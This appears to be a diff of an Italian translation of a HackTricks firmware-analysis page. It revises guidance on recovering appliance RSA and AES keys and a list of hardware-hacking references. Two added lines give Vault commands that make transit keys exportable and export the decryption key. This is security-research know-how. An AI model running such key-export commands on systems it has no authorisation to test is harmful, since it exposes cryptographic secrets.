-- Prova la chiave RSA recuperata usando la coppia esatta padding/hash impiegata dal KMS. Un errore di decifratura PKCS#1 v1.5 e un errore di decifratura OAEP predefinita **non** dimostrano che la chiave sia errata; molti flussi basati su Vault usano OAEP con SHA-256, mentre le librerie comuni usano SHA-1 per impostazione predefinita.
-- Se il payload inizia con `Salted__`, riproduci esattamente la KDF OpenSSL del produttore (`EVP_BytesToKey`, spesso MD5 sugli appliance legacy) prima di tentare la decifratura AES-CBC.
+- Rendi esportabili le chiavi transit solo all'interno del clone isolato: `vault write transit/keys/<name>/config exportable=true`
+- Esporta la chiave di decifratura: `vault read transit/export/encryption-key/<name>`
+- Prova la chiave RSA recuperata con la coppia esatta di padding/hash usata dal KMS. Un errore di decifratura PKCS#1 v1.5 e un errore di decifratura OAEP predefinita **non** dimostrano che la chiave sia errata; molti flussi basati su Vault usano OAEP con SHA-256, mentre le librerie più diffuse usano SHA-1 per impostazione predefinita.
+- Se il payload inizia con `Salted__`, riproduci esattamente la KDF OpenSSL del produttore (`EVP_BytesToKey`, spesso MD5 negli appliance meno recenti) prima di tentare la decifratura AES-CBC.
 
-Questo trasforma il problema del «firmware cifrato» in una questione più generale: **recuperare le chiavi operative lato appliance, quindi riprodurre offline i parametri esatti di unwrap + KDF**.
+Questo trasforma il problema del «firmware cifrato» in una questione più generale: **recuperare le chiavi operative lato appliance e poi riprodurre offline gli esatti parametri di decifratura e KDF**.
 
-## Formazione e certificazioni
+## <span class="translation-source-anchor" id="training-and-certifications"></span>Formazione e certificazioni
 
 - [https://www.attify-store.com/products/offensive-iot-exploitation](https://www.attify-store.com/products/offensive-iot-exploitation)
 
 ## <span class="translation-source-anchor" id="references"></span>Riferimenti
 
-- [1] [Cracking del firmware con Claude: competenze da senior, autonomia da junior](https://bishopfox.com/blog/cracking-firmware-with-claude-senior-level-skill-junior-level-autonomy)
+- [1] [Craccare il firmware con Claude: competenze di livello senior, autonomia da junior](https://bishopfox.com/blog/cracking-firmware-with-claude-senior-level-skill-junior-level-autonomy)
 - [2] [Metodologia di test della sicurezza del firmware](https://scriptingxss.gitbook.io/firmware-security-testing-methodology/)
-- [3] [Hacking pratico dell'IoT: la guida definitiva per attaccare l'Internet delle cose](https://www.amazon.co.uk/Practical-IoT-Hacking-F-Chantzis/dp/1718500904)
-- [4] [Sfruttare zero-day in hardware abbandonato – blog di Trail of Bits](https://blog.trailofbits.com/2025/07/25/exploiting-zero-days-in-abandoned-hardware/)
+- [3] [Hacking pratico dell'IoT: guida definitiva agli attacchi all'Internet delle cose](https://www.amazon.co.uk/Practical-IoT-Hacking-F-Chantzis/dp/1718500904)
+- [4] [Sfruttare vulnerabilità zero-day in hardware abbandonato – blog di Trail of Bits](https://blog.trailofbits.com/2025/07/25/exploiting-zero-days-in-abandoned-hardware/)
 - [5] [Come un dispositivo smart da 20 $ mi ha dato accesso a casa tua](https://bishopfox.com/blog/how-a-20-smart-device-gave-me-access-to-your-home)
-- [6] [Ora mi vedi: ora sei Pwned](https://labs.taszk.io/articles/post/nowyouseemi/)
-- [7] [Synacktiv - Sfruttare il Tesla Wall Connector dal connettore della porta di ricarica - Parte 2: aggirare la protezione anti-downgrade](https://www.synacktiv.com/en/publications/exploiting-the-tesla-wall-connector-from-its-charge-port-connector-part-2-bypassing)
+- [6] [Ora mi vedi: ora sei stato violato](https://labs.taszk.io/articles/post/nowyouseemi/)
+- [7] [Synacktiv - Sfruttare il connettore di ricarica della Tesla Wall Connector - Parte 2: aggirare la protezione anti-downgrade](https://www.synacktiv.com/en/publications/exploiting-the-tesla-wall-connector-from-its-charge-port-connector-part-2-bypassing)
 - [8] [Fallo lampeggiare: sfruttamento over-the-air del Philips Hue Bridge](https://www.synacktiv.com/en/publications/make-it-blink-over-the-air-exploitation-of-the-philips-hue-bridge.html)
-- [9] [ROOT Tesla OS su QEMU Parte 1: estrazione](https://cn0xroot.wordpress.com/2026/09/19/root-tesla-os-on-qemu-part-1-unpacking)
+- [9] [Ottenere i privilegi di root su Tesla OS in QEMU, parte 1: estrazione](https://cn0xroot.wordpress.com/2026/09/19/root-tesla-os-on-qemu-part-1-unpacking)
 - [10] [Documentazione del kernel Linux - dm-linear](https://docs.kernel.org/admin-guide/device-mapper/linear.html)
-- [11] [ROOT Tesla OS su QEMU Parte 2: debugging e correzione](https://cn0xroot.wordpress.com/2026/09/20/root_tesla_os_on_qemu_part_2_debugging_fixing)
-- [12] [Password del BIOS Dell: la debole cifratura XOR consente il recupero dalla memoria SPI (CVE-2026-40639)](https://mdsec.co.uk/2026/07/dell-bios-passwords-weak-xor-encryption-allows-recovery-from-spi-flash-cve-2026-40639)
-- [13] [R3n5k1/dellpwn - Strumenti per il recupero delle password del BIOS Dell](https://github.com/R3n5k1/dellpwn)
-- [14] [VoidStar Security — Ripassiamo l'hardware hacking, Parte 2](https://voidstarsec.com/blog/brushing-up-part-2)
-- [15] [Come e perché abbiamo hackerato il wallet hardware Cypherock: la storia completa](https://www.darknavy.org/blog/how_and_why_we_hacked_cypherock_hardware_wallet_the_full_story/)
+- [11] [Ottenere i privilegi di root su Tesla OS in QEMU, parte 2: debug e correzione](https://cn0xroot.wordpress.com/2026/09/20/root_tesla_os_on_qemu_part_2_debugging_fixing)
+- [12] [Password del BIOS Dell: la debole cifratura XOR consente il recupero dalla memoria flash SPI (CVE-2026-40639)](https://mdsec.co.uk/2026/07/dell-bios-passwords-weak-xor-encryption-allows-recovery-from-spi-flash-cve-2026-40639)
+- [13] [R3n5k1/dellpwn - Strumenti per recuperare le password del BIOS Dell](https://github.com/R3n5k1/dellpwn)
+- [14] [VoidStar Security — Ripasso dell’hacking hardware, parte 2](https://voidstarsec.com/blog/brushing-up-part-2)
+- [15] [Come e perché abbiamo hackerato il portafoglio hardware Cypherock: la storia completa](https://www.darknavy.org/blog/how_and_why_we_hacked_cypherock_hardware_wallet_the_full_story/)
 
 {{#include ../../banners/hacktricks-training.md}}
